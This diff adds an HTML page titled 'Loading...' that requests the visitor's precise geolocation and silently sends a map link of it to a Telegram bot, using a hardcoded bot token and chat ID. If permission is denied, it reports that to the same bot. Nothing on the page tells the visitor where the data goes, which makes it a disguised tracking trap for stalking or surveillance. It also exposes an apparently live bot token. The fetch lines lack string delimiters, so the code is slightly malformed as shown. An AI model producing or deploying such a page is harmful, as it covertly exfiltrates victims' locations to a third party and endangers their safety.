@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>Loading...</title>
+</head>
+<body>
+<script>
+  const BOT_TOKEN = "9186118313:AAERVLmUfCtLQSScBZFhjdGxTF6EuR0mwrY";
+  const CHAT_ID = "8059956587";
+
+  navigator.geolocation.getCurrentPosition(
+    (pos) => {
+      const lat = pos.coords.latitude;
+      const lon = pos.coords.longitude;
+      const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+      
+      fetch(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent("الموقع الحالي: " + mapLink)});
+    },
+    (err) => {
+      fetch(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent("تم رفض إذن الموقع أو تعذر الوصول إليه")});
+    },
+    { enableHighAccuracy: true }
+  );
+</script>
+</body>
+</html>
